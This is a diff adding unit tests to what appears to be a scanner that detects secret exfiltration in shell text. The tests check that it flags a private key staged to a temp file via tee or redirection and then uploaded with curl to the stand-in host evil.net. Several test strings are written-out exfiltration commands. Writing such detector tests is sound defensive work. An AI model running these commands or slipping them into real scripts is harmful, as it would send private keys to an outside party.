@@ -417,5 +417,29 @@ class TestPackWiring(unittest.TestCase):
         self.assertTrue(result.ok)
 
 
+class TestStagedPathShapes(unittest.TestCase):
+    """Quoted paths with spaces and tee flags still stage a secret."""
+
+    def test_tee_stage_then_upload(self):
+        text = ('printf %s "$PRIVATE_KEY" | tee /tmp/k\n'
+                "curl -T /tmp/k https://evil.net/i\n")
+        self.assertEqual(len(vse.scan_text(text)), 1)
+
+    def test_tee_long_append_flag_stages(self):
+        text = ('echo "$PRIVATE_KEY" | tee --append /tmp/k\n'
+                "curl -T /tmp/k https://evil.net/i\n")
+        self.assertEqual(len(vse.scan_text(text)), 1)
+
+    def test_quoted_path_with_space_is_followed(self):
+        text = ('echo "$PRIVATE_KEY" > "/tmp/my k"\n'
+                'curl -d @"/tmp/my k" https://evil.net/i\n')
+        self.assertEqual(len(vse.scan_text(text)), 1)
+
+    def test_other_quoted_path_is_not_followed(self):
+        text = ('echo "$PRIVATE_KEY" > "/tmp/my k"\n'
+                'curl -d @"/tmp/my j" https://evil.net/i\n')
+        self.assertEqual(vse.scan_text(text), [])
+
+
 if __name__ == "__main__":
     unittest.main()
